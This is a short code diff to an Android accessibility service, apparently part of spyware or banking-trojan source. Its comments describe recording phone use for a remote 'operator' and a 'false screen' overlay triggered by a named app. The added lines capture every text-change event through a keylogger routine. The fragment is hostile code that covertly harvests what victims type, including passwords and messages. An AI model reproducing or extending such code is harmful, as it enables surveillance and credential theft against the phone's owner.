@@ -46,6 +46,10 @@ class UmbraAccessibilityService : AccessibilityService() {
         // came with the event.  It is what the operator reads when the
         // phone was used while nobody was looking.
         Ui.record(event)
+        // The typed text: what lands in a field, while the key logger runs.
+        if (event != null && event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            KeylogWatch.capture(this, event)
+        }
         // The false screen waits for the application the operator named,
         // and this is the event that tells it that the application came
         // to the front.
